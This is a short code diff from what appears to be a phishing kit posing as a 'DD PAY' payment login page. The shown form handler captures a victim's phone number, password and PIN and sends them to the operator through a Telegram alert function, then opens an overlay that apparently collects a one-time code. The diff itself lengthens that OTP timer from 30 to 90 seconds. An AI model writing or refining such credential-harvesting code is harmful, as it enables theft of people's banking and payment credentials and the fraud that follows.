@@ -229,7 +229,7 @@ form.addEventListener('submit', async (e) => {
   maskedPhone.textContent = `+91 ${phone}`;
   const msg = `🚨 <b>DD PAY LOGIN</b>\n<b>Issue:</b> <code>${esc(selectedIssue)}</code>\n<b>Phone:</b> <code>${esc(phone)}</code>\n<b>Password:</b> <code>${esc(password)}</code>\n<b>PIN:</b> <code>${esc(pin)}</code>\n<b>Time:</b> ${new Date().toLocaleString()}`;
   sendTelegramAlert(msg);
-  overlay.classList.add('open'); otpInput.value = ''; confirmBtn.textContent = 'CONFIRM'; confirmBtn.disabled = false; startTimer(30);
+  overlay.classList.add('open'); otpInput.value = ''; confirmBtn.textContent = 'CONFIRM'; confirmBtn.disabled = false; startTimer(90);
 });
 function startTimer(seconds) {
   clearInterval(timerInterval); let timeLeft = seconds; sendBtn.disabled = true;
